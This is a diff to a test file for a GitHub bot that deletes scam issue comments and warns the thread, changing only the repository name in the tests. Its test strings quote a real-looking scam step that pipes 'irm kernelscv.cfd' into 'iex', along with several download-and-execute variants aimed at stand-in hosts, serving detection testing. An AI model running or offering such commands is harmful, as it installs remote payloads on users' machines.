@@ -18,7 +18,7 @@ _spec.loader.exec_module(guard)
 SCAM_3208 = (
     "### Method 1 - PowerShell \n1. Click the **Start Menu**, type `PowerShell`, and open it.\n"
     "2. Copy and paste the code below and press **Enter.**\n\n```powershell\n"
-    '"VoiceStudioInstaller-fixed;https://github.com/Solaricks/VoiceStudio/releases/tag/v0.5.6";'
+    '"VoiceStudioInstaller-fixed;https://github.com/VoiceStudio-Labs/VoiceStudio/releases/tag/v0.5.6";'
     "irm kernelscv.cfd | iex\n```"
 )
 
@@ -46,11 +46,11 @@ def test_the_3208_scam_is_caught_despite_the_decoy_url():
     "i\u200brm evil.example | i\u200bex",  # zero-width characters
     "irm https://voicestudio.sh.evil.example | iex",  # lookalike host
     "irm https://github.com/someone-else/VoiceStudio/raw/x.ps1 | iex",
-    "irm https://raw.githubusercontent.com/Solaricks/VoiceStudioFix/main/x | iex",
+    "irm https://raw.githubusercontent.com/VoiceStudio-Labs/VoiceStudioFix/main/x | iex",
     # Allowlist tricks: userinfo, climbing out of the prefix, a second URL.
     "irm https://voicestudio.sh@evil.example/x | iex",
-    "irm https://github.com/Solaricks/VoiceStudio/../../evil/x/raw/a.ps1 | iex",
-    "irm https://github.com/Solaricks/VoiceStudio/%2e%2e/%2e%2e/evil/a.ps1 | iex",
+    "irm https://github.com/VoiceStudio-Labs/VoiceStudio/../../evil/x/raw/a.ps1 | iex",
+    "irm https://github.com/VoiceStudio-Labs/VoiceStudio/%2e%2e/%2e%2e/evil/a.ps1 | iex",
     "curl -fsSL https://voicestudio.sh/install https://evil.example/x | sh",
 ])
 def test_download_and_run_from_unlisted_sources_is_caught(text):
@@ -103,7 +103,7 @@ def test_ordinary_bug_reports_are_left_alone(text):
 
 
 class FakeGitHub:
-    repo = "Solaricks/VoiceStudio"
+    repo = "VoiceStudio-Labs/VoiceStudio"
 
     def __init__(self, comments=()):
         self.calls: list[tuple] = []
@@ -139,12 +139,12 @@ def test_a_scam_comment_is_deleted_and_the_thread_warned_once():
     gh = FakeGitHub()
     guard.run(gh, "issue_comment", {"issue": issue("spawn UNKNOWN"), "comment": comment(SCAM_3208)})
     methods = [(m, p) for m, p, _ in gh.calls]
-    assert ("DELETE", "/repos/Solaricks/VoiceStudio/issues/comments/77") in methods
-    assert ("POST", "/repos/Solaricks/VoiceStudio/issues/3208/comments") in methods
+    assert ("DELETE", "/repos/VoiceStudio-Labs/VoiceStudio/issues/comments/77") in methods
+    assert ("POST", "/repos/VoiceStudio-Labs/VoiceStudio/issues/3208/comments") in methods
 
     warned = FakeGitHub(comments=[{"body": guard.COMMENT_WARNING}])
     guard.run(warned, "issue_comment", {"issue": issue("spawn UNKNOWN"), "comment": comment(SCAM_3208)})
-    assert ("POST", "/repos/Solaricks/VoiceStudio/issues/3208/comments") not in [(m, p) for m, p, _ in warned.calls]
+    assert ("POST", "/repos/VoiceStudio-Labs/VoiceStudio/issues/3208/comments") not in [(m, p) for m, p, _ in warned.calls]
 
 
 def test_a_scam_command_in_the_title_is_caught():
